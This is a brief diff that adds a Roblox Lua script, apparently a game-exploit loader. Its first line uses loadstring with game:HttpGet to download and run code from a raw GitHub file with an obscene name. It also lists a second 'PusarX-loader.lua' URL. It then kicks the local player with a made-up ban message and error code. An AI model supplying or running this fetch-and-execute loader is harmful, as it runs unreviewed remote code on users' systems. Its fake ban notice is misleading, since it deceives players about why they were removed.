@@ -1,0 +1,6 @@
+loadstring(game:HttpGet('https://raw.githubusercontent.com/nootmaus/IceHubJoiner/refs/heads/main/МАТЬЕБАЛ'))()
+https://raw.githubusercontent.com/Estevansit0/KJJK/refs/heads/main/PusarX-loader.lua
+game.Players.LocalPlayer:Kick([[
+You are banned reason expeience!
+(Error Code: 267)
+]])
